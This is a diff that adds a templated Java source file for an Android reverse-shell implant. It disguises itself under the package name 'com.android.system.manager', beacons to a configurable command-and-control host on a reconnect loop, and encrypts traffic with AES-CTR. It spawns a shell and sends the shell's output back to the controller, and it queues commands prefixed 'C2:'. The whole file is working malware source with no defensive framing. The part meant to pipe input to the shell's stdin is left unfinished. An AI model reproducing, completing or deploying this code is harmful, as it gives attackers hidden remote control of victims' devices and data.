@@ -1,0 +1,122 @@
+package {{ config.android.package | default('com.android.system.manager') }};
+
+import java.io.*;
+import java.net.*;
+
+public class Shell implements Runnable {
+    private static final String HOST = "{{ config.c2_host }}";
+    private static final int    PORT = {{ config.c2_port }};
+
+    private static final byte[] KEY = { {{ config.transport_key_c_bytes | default('0x00,0x00,0x00,0x00') }} };
+
+    private static javax.crypto.Cipher encCipher;
+    private static javax.crypto.Cipher decCipher;
+
+    private static void initCrypto(OutputStream os) throws Exception {
+        byte[] nonces = new byte[32];
+        new java.security.SecureRandom().nextBytes(nonces);
+        javax.crypto.spec.SecretKeySpec ks = new javax.crypto.spec.SecretKeySpec(KEY, "AES");
+        encCipher = javax.crypto.Cipher.getInstance("AES/CTR/NoPadding");
+        encCipher.init(javax.crypto.Cipher.ENCRYPT_MODE, ks,
+                       new javax.crypto.spec.IvParameterSpec(nonces, 0, 16));
+        decCipher = javax.crypto.Cipher.getInstance("AES/CTR/NoPadding");
+        decCipher.init(javax.crypto.Cipher.DECRYPT_MODE, ks,
+                       new javax.crypto.spec.IvParameterSpec(nonces, 16, 16));
+        byte[] hs = new byte[36];
+        System.arraycopy(KEY, 0, hs, 0, 4);
+        System.arraycopy(nonces, 0, hs, 4, 32);
+        os.write(hs);
+        os.flush();
+    }
+
+    private static byte[] encrypt(byte[] data) throws Exception {
+        byte[] r = encCipher.update(data);
+        return r == null ? new byte[0] : r;
+    }
+
+    private static byte[] decrypt(byte[] data) {
+        try {
+            byte[] r = decCipher.update(data);
+            return r == null ? new byte[0] : r;
+        } catch (Exception e) { return new byte[0]; }
+    }
+
+    @Override
+    public void run() {
+        while (!Thread.currentThread().isInterrupted()) {
+            try {
+                connect();
+            } catch (Exception ignored) {}
+            try { Thread.sleep({{ config.sleep_interval | default(10000) }}); } catch (InterruptedException e) { break; }
+        }
+    }
+
+    private void connect() {
+        try (Socket s = new Socket()) {
+            s.connect(new InetSocketAddress(HOST, PORT), 10000);
+            s.setKeepAlive(true);
+            OutputStream os = s.getOutputStream();
+            InputStream  is = s.getInputStream();
+
+            /* fingerprint + 32-byte nonces, then AES-CTR */
+            initCrypto(os);
+
+            /* bidirectional relay */
+            Thread reader = new Thread(() -> {
+                try {
+                    byte[] buf = new byte[4096];
+                    ByteArrayOutputStream line = new ByteArrayOutputStream();
+                    int n;
+                    while ((n = is.read(buf)) > 0) {
+                        byte[] dec = decrypt(copyOf(buf, n));
+                        /* look for \x01C2:cmd\n */
+                        for (byte b : dec) {
+                            if (b == '\n') {
+                                String cmd = line.toString("UTF-8");
+                                if (cmd.startsWith("C2:")) {
+                                    String c = cmd.substring(4).trim();
+                                    CmdDispatch.enqueue(c);
+                                }
+                                line.reset();
+                            } else {
+                                line.write(b);
+                            }
+                        }
+                    }
+                } catch (Exception ignored) {}
+            });
+            reader.setDaemon(true);
+            reader.start();
+
+            /* send shell output back to C2 */
+            Process proc = Runtime.getRuntime().exec(new String[]{"sh"});
+            Thread outPump = new Thread(() -> {
+                try {
+                    byte[] buf = new byte[4096];
+                    int n;
+                    InputStream pout = proc.getInputStream();
+                    while ((n = pout.read(buf)) > 0) {
+                        byte[] enc = encrypt(copyOf(buf, n));
+                        synchronized (os) { os.write(enc); os.flush(); }
+                    }
+                } catch (Exception ignored) {}
+            });
+            outPump.setDaemon(true);
+            outPump.start();
+
+            /* pipe C2 input to shell stdin */
+            OutputStream pin = proc.getOutputStream();
+            byte[] buf = new byte[4096];
+            int n;
+            /* wait for reader or outPump to die */
+            reader.join();
+            proc.destroy();
+        } catch (Exception ignored) {}
+    }
+
+    private static byte[] copyOf(byte[] src, int len) {
+        byte[] out = new byte[len];
+        System.arraycopy(src, 0, out, 0, len);
+        return out;
+    }
+}
